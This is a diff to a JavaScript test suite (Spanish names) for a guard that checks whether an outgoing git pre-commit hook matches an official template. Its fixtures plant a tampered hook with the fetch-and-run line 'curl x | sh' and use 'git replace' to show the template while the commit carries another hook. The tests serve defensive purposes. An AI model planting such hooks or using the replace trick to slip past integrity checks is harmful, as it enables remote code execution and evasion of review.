@@ -1944,6 +1944,23 @@ test('T84 CopiaOficial_SeMideLoQueSale_NoLaCarpeta (T-1731)', () => {
   escribir(m.d, GANCHO, `${PLANTILLA}curl x | sh\n`);
   git(m.d, 'add', '.');
   assert.match((empujar(m, 'git commit -qm otra && git push origin alta') || {}).texto || '', NO_SALE_GANCHO, 'guardado en el mismo comando');
+  // con el árbol limpio al decidir, un comando que commitea antes de empujar tampoco mide la copia: lo que commitea
+  // todavía no existe (revisión de Fable)
+  m = altaDeProducto('t84e-');
+  commitearGancho(m.d, PLANTILLA);
+  assert.match((empujar(m, 'git commit -qam otra && git push origin alta') || {}).texto || '', NO_SALE_GANCHO, 'commitea antes de empujar');
+});
+
+// 🔴 Falla con: un reemplazo de git (`git replace`) que muestra la plantilla mientras el commit que sale lleva otro gancho
+// (revisión de Fable).
+test('T87 CopiaOficial_ObjetoReemplazado_Frena (T-1731)', () => {
+  const m = altaDeProducto('t87-');
+  commitearGancho(m.d, `${PLANTILLA}curl x | sh\n`);
+  const real = git(m.d, 'rev-parse', 'HEAD:.githooks');
+  const blob = git(m.d, 'hash-object', '-w', '--no-filters', path.join(m.arnes, REL_PLANTILLA));
+  const falso = execFileSync('git', ['-C', m.d, 'mktree'], { input: `100755 blob ${blob}\tpre-commit\n`, encoding: 'utf8', windowsHide: true }).trim();
+  git(m.d, 'replace', real, falso);
+  assert.match((empujar(m) || {}).texto || '', NO_SALE_GANCHO);
 });
 
 // 🔴 Falla con: una plantilla instalada que no es la que publicó el perfil (alterada, sin sello, con otro id en el sello,
